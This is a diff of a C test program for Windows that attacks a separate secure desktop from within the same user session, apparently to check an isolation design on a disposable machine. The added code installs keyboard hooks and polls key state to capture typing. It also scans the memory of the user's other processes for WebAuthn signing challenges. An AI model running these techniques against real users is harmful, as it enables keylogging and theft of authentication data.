@@ -1,13 +1,13 @@
-// A trial, not part of secret: can a helper in the user's session show a screen that the user's other
-// programs cannot read, draw on, type into or leave unnoticed? See screen.ps1.
+// Attacks the separate screen from the same session, first with a window on the normal desktop, to see that
+// the attacks work there. Only for windows-screen.ps1, on a disposable computer.
 //
-//   screen service           the tiny service, which only starts the helper in the user's session
-//   screen helper            the window, first on the normal desktop as a control and then on its own one
-//   screen attack PHASE      a program in the same session, of the session's own user or of another one
-//   screen limited WORDS     starts itself with WORDS as this user, but without an administrator's rights, as
-//                            every program that a user starts from the desktop
-//   screen covering          returns the process of a window that would cover the control
-//   screen facts             sessions, and who may open the window station and the normal desktop
+//   attack window PHASE      the attacks. PHASE is control or own
+//   attack search            looks for what is to be signed in the memory of every program of this user
+//   attack hold TEXT         a program that has it in its memory, as a control for `search`
+//   attack limited WORDS     starts itself with WORDS as this user, but without an administrator's rights, as
+//                            every program that a user starts from the desktop. WORDS can be `run` and another
+//                            program with its words
+//   attack covering          returns the process of a window that would cover the control
 #define COBJMACROS
 #include <windows.h>
 #include <initguid.h>
@@ -21,308 +21,8 @@
 
 #define COLOR RGB(1, 178, 163)
 #define NUDGE (WM_APP + 1)
-static const wchar_t *root = L"C:\\ScreenTrial\\";
-static const wchar_t *name = L"SecretScreenTrial";
-
-static void write_line(const wchar_t *file, const char *format, ...) {
-  char text[1024];
-  va_list all;
-  va_start(all, format);
-  int length = vsnprintf(text, sizeof text - 2, format, all);
-  va_end(all);
-  if (length < 0 || length > (int)sizeof text - 3) length = sizeof text - 3;
-  text[length++] = '\n';
-  wchar_t path[MAX_PATH];
-  swprintf(path, MAX_PATH, L"%ls%ls", root, file);
-  HANDLE out = CreateFileW(path, FILE_APPEND_DATA, 7, NULL, OPEN_ALWAYS, 0, NULL);
-  DWORD done;
-  if (out == INVALID_HANDLE_VALUE) return;
-  WriteFile(out, text, (DWORD)length, &done, NULL);
-  CloseHandle(out);
-}
-#define LOG(...) write_line(L"log.txt", __VA_ARGS__)
-
-static int exists(const wchar_t *file) {
-  wchar_t path[MAX_PATH];
-  swprintf(path, MAX_PATH, L"%ls%ls", root, file);
-  return GetFileAttributesW(path) != INVALID_FILE_ATTRIBUTES;
-}
-
-static void describe(HANDLE object, const char *what) {
-  BYTE buffer[8192];
-  DWORD size;
-  SECURITY_INFORMATION all = OWNER_SECURITY_INFORMATION | DACL_SECURITY_INFORMATION | LABEL_SECURITY_INFORMATION;
-  wchar_t *text;
-  if (!GetUserObjectSecurity(object, &all, buffer, sizeof buffer, &size)
-    || !ConvertSecurityDescriptorToStringSecurityDescriptorW(buffer, SDDL_REVISION_1, all, &text, NULL)) {
-    printf("%s: error %lu\n", what, GetLastError());
-    return;
-  }
-  printf("%s: %ls\n", what, text);
-  LocalFree(text);
-}
-
-static int facts(void) {
-  DWORD own = 0;
-  ProcessIdToSessionId(GetCurrentProcessId(), &own);
-  printf("own session %lu, console session %lu\n", own, WTSGetActiveConsoleSessionId());
-  WTS_SESSION_INFOW *all;
-  DWORD count;
-  if (WTSEnumerateSessionsW(NULL, 0, 1, &all, &count))
-    for (DWORD i = 0; i < count; i++) {
-      wchar_t *user = NULL;
-      DWORD size;
-      WTSQuerySessionInformationW(NULL, all[i].SessionId, WTSUserName, &user, &size);
-      printf("session %lu %ls state %d user %s\n", all[i].SessionId, all[i].pWinStationName, all[i].State,
-        user && *user ? "yes" : "none");
-    }
-  wchar_t station[100] = L"";
-  DWORD size;
-  GetUserObjectInformationW(GetProcessWindowStation(), UOI_NAME, station, sizeof station, &size);
-  USEROBJECTFLAGS flags = {0};
-  GetUserObjectInformationW(GetProcessWindowStation(), UOI_FLAGS, &flags, sizeof flags, &size);
-  printf("window station %ls, visible %d\n", station, (flags.dwFlags & WSF_VISIBLE) != 0);
-  describe(GetProcessWindowStation(), "station");
-  describe(GetThreadDesktop(GetCurrentThreadId()), "desktop");
-  HDESK input = OpenInputDesktop(0, FALSE, READ_CONTROL);
-  printf("input desktop: %s, error %lu\n", input ? "opened" : "no", input ? 0 : GetLastError());
-  printf("screen %d x %d, monitors %d\n", GetSystemMetrics(SM_CXSCREEN), GetSystemMetrics(SM_CYSCREEN),
-    GetSystemMetrics(SM_CMONITORS));
-  return 0;
-}
-
-// The tiny service
-
-static SERVICE_STATUS_HANDLE status;
-static void WINAPI control(DWORD code) { (void)code; }
-static void report(DWORD state, DWORD error) {
-  SERVICE_STATUS now = {.dwServiceType = SERVICE_WIN32_OWN_PROCESS, .dwCurrentState = state,
-    .dwWin32ExitCode = error};
-  SetServiceStatus(status, &now);
-}
-
-static DWORD start_helper(void) {
-  HANDLE own, copy, weak;
-  DWORD session = WTSGetActiveConsoleSessionId();
-  WTS_SESSION_INFOW *all;
-  DWORD count;
-  // Whichever has a user. The real one gets the session from the connection.
-  if (WTSEnumerateSessionsW(NULL, 0, 1, &all, &count))
-    for (DWORD i = 0; i < count; i++)
-      if (all[i].State == WTSActive) session = all[i].SessionId;
-  if (!OpenProcessToken(GetCurrentProcess(), MAXIMUM_ALLOWED, &own)) return GetLastError();
-  BYTE privileges[2048];
-  DWORD size;
-  if (GetTokenInformation(own, TokenPrivileges, privileges, sizeof privileges, &size)) {
-    TOKEN_PRIVILEGES *list = (TOKEN_PRIVILEGES *)privileges;
-    for (DWORD i = 0; i < list->PrivilegeCount; i++) {
-      wchar_t text[64];
-      DWORD length = 64;
-      LookupPrivilegeNameW(NULL, &list->Privileges[i].Luid, text, &length);
-      LOG("service has %ls", text);
-      list->Privileges[i].Attributes = SE_PRIVILEGE_ENABLED;
-    }
-    AdjustTokenPrivileges(own, FALSE, list, 0, NULL, NULL);
-  }
-  if (!DuplicateTokenEx(own, MAXIMUM_ALLOWED, NULL, SecurityImpersonation, TokenPrimary, &copy)) {
-    LOG("copy: error %lu", GetLastError());
-    return GetLastError();
-  }
-  if (!SetTokenInformation(copy, TokenSessionId, &session, sizeof session)) {
-    DWORD error = GetLastError();
-    LOG("session %lu: error %lu", session, error);
-    return error;
-  }
-  // The helper keeps the name of the system, but none of its privileges and no administrator's rights.
-  BYTE administrators[SECURITY_MAX_SID_SIZE];
-  size = sizeof administrators;
-  CreateWellKnownSid(WinBuiltinAdministratorsSid, NULL, administrators, &size);
-  SID_AND_ATTRIBUTES off = {administrators, 0};
-  if (!CreateRestrictedToken(copy, DISABLE_MAX_PRIVILEGE, 1, &off, 0, NULL, 0, NULL, &weak)) {
-    LOG("restrict: error %lu", GetLastError());
-    return GetLastError();
-  }
-  wchar_t program[MAX_PATH], command[MAX_PATH + 20];
-  GetModuleFileNameW(NULL, program, MAX_PATH);
-  swprintf(command, MAX_PATH + 20, L"\"%ls\" helper", program);
-  STARTUPINFOW how = {.cb = sizeof how, .lpDesktop = L"winsta0\\default"};
-  PROCESS_INFORMATION made;
-  if (!CreateProcessAsUserW(weak, program, command, NULL, NULL, FALSE, CREATE_NO_WINDOW, NULL, NULL, &how, &made)) {
-    DWORD error = GetLastError();
-    LOG("start: error %lu", error);
-    return error;
-  }
-  LOG("helper started in session %lu", session);
-  return 0;
-}
-
-static void WINAPI service_main(DWORD count, wchar_t **words) {
-  (void)count, (void)words;
-  status = RegisterServiceCtrlHandlerW(name, control);
-  report(SERVICE_RUNNING, 0);
-  report(SERVICE_STOPPED, start_helper());
-}
-
-// The helper
-
-static volatile LONG typed, nudged, closed;
-static HDESK screen;
-static wchar_t screen_name[64] = L"Default";
-
-static LRESULT CALLBACK window_does(HWND window, UINT message, WPARAM w, LPARAM l) {
-  switch (message) {
-  case WM_CHAR: InterlockedIncrement(&typed); return 0;
-  case NUDGE: InterlockedIncrement(&nudged); return 0;
-  case WM_CLOSE: InterlockedIncrement(&closed); return 0;
-  case WM_PAINT: {
-    PAINTSTRUCT paint;
-    RECT all;
-    HDC dc = BeginPaint(window, &paint);
-    GetClientRect(window, &all);
-    HBRUSH brush = CreateSolidBrush(COLOR);
-    FillRect(dc, &all, brush);
-    DeleteObject(brush);
-    EndPaint(window, &paint);
-    return 0;
-  }
-  }
-  return DefWindowProcW(window, message, w, l);
-}
-
-static DWORD WINAPI window_thread(void *phase) {
-  if (screen && !SetThreadDesktop(screen)) LOG("SetThreadDesktop: error %lu", GetLastError());
-  wchar_t kind[40];
-  swprintf(kind, 40, L"trial-%ls", (wchar_t *)phase);
-  WNDCLASSW class = {.lpfnWndProc = window_does, .hInstance = GetModuleHandleW(NULL), .lpszClassName = kind};
-  RegisterClassW(&class);
-  HWND window = CreateWindowExW(WS_EX_TOPMOST, kind, L"made-up request", WS_POPUP | WS_VISIBLE, 0, 0, 400, 300,
-    NULL, NULL, class.hInstance, NULL);
-  if (!window) LOG("window: error %lu", GetLastError());
-  // Windows also stops messages from programs with fewer rights. Without that, only the desktop is left.
-  for (UINT m = WM_CHAR; m; m = m == WM_CHAR ? NUDGE : m == NUDGE ? WM_CLOSE : 0)
-    ChangeWindowMessageFilterEx(window, m, MSGFLT_ALLOW, NULL);
-  SetForegroundWindow(window);
-  SetFocus(window);
-  UpdateWindow(window);
-  char line[200];
-  snprintf(line, sizeof line, "%lu %lu %llu %ls", GetCurrentProcessId(), GetCurrentThreadId(),
-    (unsigned long long)(UINT_PTR)window, screen_name);
-  wchar_t file[60];
-  swprintf(file, 60, L"window-%ls.txt", (wchar_t *)phase);
-  write_line(file, "%s", line);
-  MSG message;
-  for (;;) {
-    while (PeekMessageW(&message, NULL, 0, 0, PM_REMOVE)) {
-      TranslateMessage(&message);
-      DispatchMessageW(&message);
-    }
-    swprintf(file, 60, L"type-%ls", (wchar_t *)phase);
-    wchar_t path[MAX_PATH];
-    swprintf(path, MAX_PATH, L"%ls%ls", root, file);
-    if (DeleteFileW(path)) {
-      // Stands in for the user's keyboard.
-      INPUT keys[2] = {{.type = INPUT_KEYBOARD, .ki.wVk = 'Q'}, {.type = INPUT_KEYBOARD, .ki.wVk = 'Q', .ki.dwFlags = KEYEVENTF_KEYUP}};
-      LONG before = typed;
-      // Windows itself hides what is typed into a window with more rights. For the control, the keys go to
-      // a window of the attacker's own level, such as a browser would have.
-      HWND target = wcscmp((wchar_t *)phase, L"own") ? FindWindowW(L"spy", NULL) : NULL;
-      SetForegroundWindow(target ? target : window);
-      if (!target) SetActiveWindow(window);
-      if (!target) SetFocus(window);
-      Sleep(200);
-      LONG sent = 0, down = 0;
-      for (int i = 0; i < 20; i++) {
-        sent += (LONG)SendInput(1, &keys[0], sizeof(INPUT));
-        Sleep(20);
-        if (GetAsyncKeyState('Q') & 0x8001) down++;
-        SendInput(1, &keys[1], sizeof(INPUT));
-        while (PeekMessageW(&message, NULL, 0, 0, PM_REMOVE)) {
-          TranslateMessage(&message);
-          DispatchMessageW(&message);
-        }
-      }
-      LOG("phase %ls: own keys sent %ld, down %ld, received %ld of 20, focus %d", (wchar_t *)phase, sent, down,
-        typed - before, GetFocus() == window);
-      InterlockedExchange(&typed, 0);
-    }
-    swprintf(file, 60, L"end-%ls", (wchar_t *)phase);
-    if (exists(file)) break;
-    Sleep(5);
-  }
-  LOG("phase %ls: foreign keys %ld, messages %ld, close %ld", (wchar_t *)phase, typed, nudged, closed);
-  DestroyWindow(window);
-  typed = nudged = closed = 0;
-  return 0;
-}
-
-static int is_shown(void) {
-  wchar_t now[64] = L"";
-  DWORD size;
-  HDESK input = OpenInputDesktop(0, FALSE, DESKTOP_READOBJECTS);
-  if (!input) return -1;
-  GetUserObjectInformationW(input, UOI_NAME, now, sizeof now, &size);
-  CloseDesktop(input);
-  return !wcscmp(now, screen_name);
-}
-
-static int helper(void) {
-  HANDLE token;
-  BYTE buffer[1024];
-  DWORD size;
-  OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &token);
-  GetTokenInformation(token, TokenPrivileges, buffer, sizeof buffer, &size);
-  LOG("helper has %lu privileges", ((TOKEN_PRIVILEGES *)buffer)->PrivilegeCount);
-  WaitForSingleObject(CreateThread(NULL, 0, window_thread, L"control", 0, NULL), INFINITE);
-
-  LUID number;
-  AllocateLocallyUniqueId(&number);
-  swprintf(screen_name, 64, L"Secret-%08lx%08lx", GetTickCount(), number.LowPart);
-  SECURITY_ATTRIBUTES only = {sizeof only, NULL, FALSE};
-  const wchar_t *who = exists(L"sabotage-access") ? L"D:P(A;;GA;;;WD)" : L"D:P(A;;GA;;;SY)";
-  if (!ConvertStringSecurityDescriptorToSecurityDescriptorW(who, SDDL_REVISION_1, &only.lpSecurityDescriptor, NULL))
-    LOG("access: error %lu", GetLastError());
-  screen = CreateDesktopW(screen_name, NULL, NULL, 0, GENERIC_ALL, &only);
-  if (!screen) {
-    LOG("desktop: error %lu", GetLastError());
-    return 1;
-  }
-  HANDLE window = CreateThread(NULL, 0, window_thread, L"own", 0, NULL);
-  Sleep(300);
-  if (!SwitchDesktop(screen)) LOG("switch: error %lu", GetLastError());
-  Sleep(300);
-  LOG("own desktop shown: %d", is_shown());
-  if (exists(L"hello.ps1")) {
-    // What Windows Hello says to the system's account, on this desktop.
-    wchar_t where[100], command[400];
-    swprintf(where, 100, L"winsta0\\%ls", screen_name);
-    swprintf(command, 400, L"cmd.exe /c powershell.exe -NoProfile -ExecutionPolicy Bypass -File %lshello.ps1 -Part prompt -Seconds 4 -Title %ls > %lshello.txt 2>&1", root, screen_name, root);
-    STARTUPINFOW how = {.cb = sizeof how, .lpDesktop = where, .dwFlags = STARTF_USESHOWWINDOW};
-    PROCESS_INFORMATION made;
-    if (!CreateProcessW(NULL, command, NULL, NULL, FALSE, 0, NULL, NULL, &how, &made)) LOG("hello: error %lu", GetLastError());
-    else WaitForSingleObject(made.hProcess, 90000);
-    LOG("after hello, own desktop shown: %d", is_shown());
-  }
-  int before = 1;
-  while (WaitForSingleObject(window, 5) == WAIT_TIMEOUT) {
-    int now = is_shown();
-    if (now != before) {
-      LOG("noticed: own desktop shown %d", now);
-      before = now;
-      if (now != 1 && exists(L"switch-back")) {
-        Sleep(200);
-        int back = SwitchDesktop(screen);
-        LOG("switched back: %d, error %lu", back, back ? 0 : GetLastError());
-      }
-    }
-  }
-  HDESK normal = OpenDesktopW(L"Default", 0, FALSE, DESKTOP_SWITCHDESKTOP);
-  LOG("back to normal: %d", normal && SwitchDesktop(normal));
-  CloseDesktop(screen);
-  write_line(L"done.txt", "done");
-  return 0;
-}
-
-// The attacker
+#define KEY VK_F13
+static const wchar_t *root = L"C:\\SecretPerson\\";
 
 static volatile LONG hooked, raw_seen, state_seen, events;
 static int bad;
@@ -337,7 +37,7 @@ static void result(const char *what, int good, const char *format, ...) {
   fflush(stdout);
 }
 static LRESULT CALLBACK low_hook(int code, WPARAM w, LPARAM l) {
-  if (code == HC_ACTION && ((KBDLLHOOKSTRUCT *)l)->vkCode == 'Q') InterlockedIncrement(&hooked);
+  if (code == HC_ACTION && ((KBDLLHOOKSTRUCT *)l)->vkCode == KEY) InterlockedIncrement(&hooked);
   return CallNextHookEx(NULL, code, w, l);
 }
 static LRESULT CALLBACK spy_does(HWND window, UINT message, WPARAM w, LPARAM l) {
@@ -364,7 +64,7 @@ static DWORD WINAPI spy(void *thread) {
 static DWORD WINAPI watch_keys(void *none) {
   (void)none;
   for (;;) {
-    if (GetAsyncKeyState('Q') & 0x8001) InterlockedIncrement(&state_seen);
+    if (GetAsyncKeyState(KEY) & 0x8001) InterlockedIncrement(&state_seen);
     Sleep(2);
   }
 }
@@ -485,7 +185,14 @@ static int limited(int count, wchar_t **words) {
   }
   wchar_t program[MAX_PATH], command[MAX_PATH + 100];
   GetModuleFileNameW(NULL, program, MAX_PATH);
-  swprintf(command, MAX_PATH + 100, L"\"%ls\" %ls %ls", program, words[2], count > 3 ? words[3] : L"");
+  // Another program with `run`, or this one.
+  int is_other = !wcscmp(words[2], L"run");
+  if (is_other) wcscpy(program, words[3]);
+  swprintf(command, MAX_PATH + 100, L"\"%ls\"", program);
+  for (int i = is_other ? 4 : 2; i < count; i++) {
+    wcscat(command, L" ");
+    wcscat(command, words[i]);
+  }
   STARTUPINFOW how = {.cb = sizeof how, .dwFlags = STARTF_USESTDHANDLES, .hStdOutput = GetStdHandle(STD_OUTPUT_HANDLE),
     .hStdError = GetStdHandle(STD_ERROR_HANDLE)};
   SetHandleInformation(how.hStdOutput, HANDLE_FLAG_INHERIT, HANDLE_FLAG_INHERIT);
@@ -694,8 +401,55 @@ static int attack(const wchar_t *phase) {
   return bad;
 }
 
+static BOOL search_in(HANDLE process, const char *wanted, size_t length) {
+  static char buffer[1 << 20];
+  MEMORY_BASIC_INFORMATION part;
+  for (char *at = NULL; VirtualQueryEx(process, at, &part, sizeof part); at = (char *)part.BaseAddress + part.RegionSize) {
+    if (part.State != MEM_COMMIT || (part.Protect & (PAGE_GUARD | PAGE_NOACCESS))) continue;
+    // Overlaps, so that nothing is missed between two pieces.
+    for (SIZE_T from = 0; from < part.RegionSize; from += sizeof buffer - 200) {
+      SIZE_T count = 0;
+      ReadProcessMemory(process, (char *)part.BaseAddress + from, buffer, min(sizeof buffer, part.RegionSize - from), &count);
+      for (SIZE_T i = 0; i + length <= count; i++)
+        if (buffer[i] == wanted[0] && !memcmp(buffer + i, wanted, length)) return TRUE;
+    }
+  }
+  return FALSE;
+}
+
+/// The start of what a key signs here, put together so that this program does not find itself. What comes
+/// right after it, the challenge, is what another program would need.
+static void make_wanted(char *text, size_t size) {
+  snprintf(text, size, "{\"type\":\"webauthn.%s\",\"challenge\":\"", "get");
+}
+
+static int search(void) {
+  char wanted[60];
+  make_wanted(wanted, sizeof wanted);
+  WTS_PROCESS_INFOW *all;
+  DWORD count, session, found = 0, opened = 0;
+  ProcessIdToSessionId(GetCurrentProcessId(), &session);
+  who_am_i();
+  if (!WTSEnumerateProcessesW(NULL, 0, 1, &all, &count)) return 1;
+  for (DWORD i = 0; i < count; i++) {
+    if (all[i].SessionId != session || all[i].ProcessId == GetCurrentProcessId()) continue;
+    HANDLE process = OpenProcess(PROCESS_VM_READ | PROCESS_QUERY_INFORMATION, FALSE, all[i].ProcessId);
+    // Which program shows Windows' own window, and whether this one can read it.
+    if (wcsstr(all[i].pProcessName, L"Cred") || wcsstr(all[i].pProcessName, L"secret"))
+      printf("        %ls: %s\n", all[i].pProcessName, process ? "can be read" : "cannot be read");
+    if (!process) continue;
+    opened++;
+    if (search_in(process, wanted, strlen(wanted))) {
+      printf("found in %ls\n", all[i].pProcessName);
+      found++;
+    }
+    CloseHandle(process);
+  }
+  printf("searched %lu programs, found %lu\n", opened, found);
+  return 0;
+}
+
 int wmain(int count, wchar_t **words) {
-  if (count > 1 && !wcscmp(words[1], L"facts")) return facts();
   if (count > 1 && !wcscmp(words[1], L"covering")) {
     // The process of a window of Windows itself that covers even the topmost ones, such as its start menu.
     wchar_t kind[60] = L"";
@@ -705,12 +459,16 @@ int wmain(int count, wchar_t **words) {
     GetWindowThreadProcessId(top, &process);
     return wcscmp(kind, L"Windows.UI.Core.CoreWindow") ? 0 : (int)process;
   }
-  if (count > 1 && !wcscmp(words[1], L"helper")) return helper();
-  if (count > 2 && !wcscmp(words[1], L"attack")) return attack(words[2]);
-  if (count > 2 && !wcscmp(words[1], L"limited")) return limited(count, words);
-  if (count > 1 && !wcscmp(words[1], L"service")) {
-    SERVICE_TABLE_ENTRYW table[] = {{(wchar_t *)name, service_main}, {NULL, NULL}};
-    return !StartServiceCtrlDispatcherW(table);
+  if (count > 2 && !wcscmp(words[1], L"window")) return attack(words[2]);
+  if (count > 1 && !wcscmp(words[1], L"search")) return search();
+  if (count > 1 && !wcscmp(words[1], L"hold")) {
+    char *text = malloc(200);
+    make_wanted(text, 200);
+    printf("holding\n");
+    fflush(stdout);
+    Sleep(60000);
+    return text[0] == 0;
   }
+  if (count > 2 && !wcscmp(words[1], L"limited")) return limited(count, words);
   return 2;
 }
